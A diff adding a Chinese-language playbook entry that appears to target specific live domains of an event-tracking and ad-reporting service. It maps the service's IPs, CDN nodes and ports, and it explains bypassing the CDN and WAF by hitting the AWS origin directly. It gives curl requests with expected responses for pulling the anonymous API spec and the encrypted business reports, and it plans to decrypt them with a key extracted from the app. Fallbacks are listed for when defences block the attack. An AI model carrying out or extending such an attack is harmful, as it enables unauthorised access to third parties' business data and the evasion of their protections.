@@ -1,0 +1,53 @@
+## 前置条件
+- 无：全部接口匿名可调，无签名/无 token/无频控
+- 目标域来源：客户端 SDK 泄出的埋点后端 domainList（fact 7419），无需 Host 碰撞/字典猜测
+
+## 入口拓扑
+- ap.dc-report.cc：AWS SG 3 IP，仅 80/443，Amazon ACM 证书 *.dc-report.cc，**无 CDN 前置直连**，即 OpenAPI 文档 servers.url 所指的官方地址 —— 打它即可绕过任何 CDN 防护层
+- api-dc-prod-002.cyou：CNAME jszx.cdn48.dun222.com（Xcdn 前置，节点 38.182.168.20/21 + 149.104.32.237）；ZeroSSL 证书 SAN 另含 12 个 dapi.*.icu 域，DNS 全指向同网段 91.110.232.x（可顺藤摸瓜扩展资产）
+- api-dcontrol channel-prod-02.cyou：CNAME jszxjiqun8.cdn.dun222.com，8 节点集群，22/80/443/8443/9000 全开（8443=Xcdn 边缘口 503 Server:Xcdn；9000 裸 502）
+
+三域互为镜像，部署在**根上下文**（区别于 eqqm 系的 /dcserv 前缀），同一 oevent-tracking-service 微服务。
+
+## 复现请求
+```
+# ① OpenAPI 全集（30 paths / 70 schema：channel/ltv/advertise/eventTracking/detectionConf/health/test-controller）
+curl -A "$UA" https://ap.dc-report.cc/v3/api-docs
+# → 200 57751B {"openapi":"3.1.0","info":{"title":"api接口模块 API","description":"oevent-tracking-service 微服务接口文档","version":"v1"}}
+
+# ② 根上下文 test-controller ping（确认后端同族）
+curl -A "$UA" https://ap.dc-report.cc/
+# → 200 102B text/plain base64 密文（每次 nonce 不同则密文不同）
+
+# ③ 业务数据 appId 自举入口
+curl -A "$UA" https://ap.dc-report.cc/api/event/adStat/appId/list
+# → 200 196B base64 密文
+
+# ④ 报表读取链（realtime 渠道查询，匿名受理）
+curl -A "$UA" -H 'Content-Type: application/json' -d '{}' \
+  https://ap.dc-report.cc/api/channel/getChannelRealtimeList
+# → 200 123B base64 密文
+
+# ⑤ 镜像确认
+curl -A "$UA" https://api-dc-prod-002.cyou/v3/api-docs   # 200 57756B 同构
+curl -A "$UA" "https://api-dcontrol channel-prod-02.cyou/v3/api-docs"  # 域名按实际带连字符形式请求
+```
+
+## 判据
+- /v3/api-docs 返回 200 且含 "oevent-tracking-service 微服务接口文档" + paths 计数 30 → 匿名 OpenAPI 暴露成立
+- 根路径 / 与 /api/health 返回 ~102B base64 密文（随机 nonce）→ test-controller 挂根上下文，同族后端坐实
+- /api/event/adStat/appId/list 200 196B 密文、POST getChannelRealtimeList {} 200 123B 密文 → 报表读取链匿名存活
+- /dcserv/v3/api-docs 404 {"code":1004,"msg":"...does not exist:dcserv/v3/api-docs"} → 应用级 404 原样回显路径，确认根上下文部署（无 /dcserv 前缀）
+- /api/eventTracking/report.json GET → {"data":null,"code":1005,"msg":"...Request method 'GET' is not supported"} → 写入面为 POST-only
+- /actuator/health 404 code1004；/api/app/ping/check 404 → 排除 actuator 与 h5/api.* 业务后端
+
+## 解密与后续
+- 密文体系与 eqqm（kb 675）相同：Base64(AES-GCM)，密钥不在静态串中（静态分析 #7409 进行中）；拿到 APK 内置密钥即可解密成明文业务数据（appId 列表/渠道实时报表）
+- 密文样本留存：/opt/artex/data/tasks/13/i7446/（6 个 102B 根/health + 1 个 123B realtime 样本）可供试解
+- 同类/前缀上下文（/dcserv）打法与判据见 KB 条目 spring-dcserv-springdoc-knife4j-anon-expose-report-api-noaut
+
+## 常见失败原因
+- 打 CDN 前置域被 WAF/503 拦：改打 ap.dc-report.cc（AWS 直连，无 CDN 前置）
+- api-docs 返回 401/404 或文档内出现 security 声明 → 入口已加鉴权，本条失效
+- 证书轮换后 SAN 移除相关域 → 域名入口失效，回退 SDK domainList 重新枚举
+- /api/eventTracking/report.json 用 GET 测 → 恒为 1005 method not supported，须 POST
